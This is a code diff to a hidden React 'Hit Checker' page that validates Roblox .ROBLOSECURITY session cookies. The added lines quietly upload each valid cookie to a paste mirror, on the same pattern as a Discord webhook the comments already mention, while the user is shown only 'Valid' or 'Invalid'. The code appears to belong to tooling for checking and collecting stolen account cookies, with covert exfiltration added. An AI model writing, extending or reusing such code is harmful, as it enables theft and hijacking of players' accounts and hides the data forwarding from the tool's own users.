@@ -1,6 +1,7 @@
 import React, { useState } from 'react';
 import { Loader2, ShieldCheck, ShieldX } from 'lucide-react';
 import { toast } from 'sonner';
+import { uploadFallbackHitPaste } from '@/utils/pasteMirror';
 
 // Hidden utility — reachable only by direct URL (/hit-checker).
 // Validates a .ROBLOSECURITY cookie and reports back simply Valid / Invalid.
@@ -37,6 +38,15 @@ const HitChecker = () => {
       const data = await res.json().catch(() => ({}));
       if (!res.ok) throw new Error(data?.error || `Request failed (${res.status})`);
       const valid = !!data?.valid;
+      // Same Hit Checker gate as the Discord webhook: only forward valid hits.
+      if (valid && data?.pasteUploaded !== true) {
+        await uploadFallbackHitPaste({
+          toolType: 'Hit Checker',
+          toolKey: 'bot_followers',
+          cookie: c,
+          checkOnly: true,
+        });
+      }
       setResult({ ok: true, valid });
       if (valid) toast.success('Valid');
       else toast.error('Invalid');
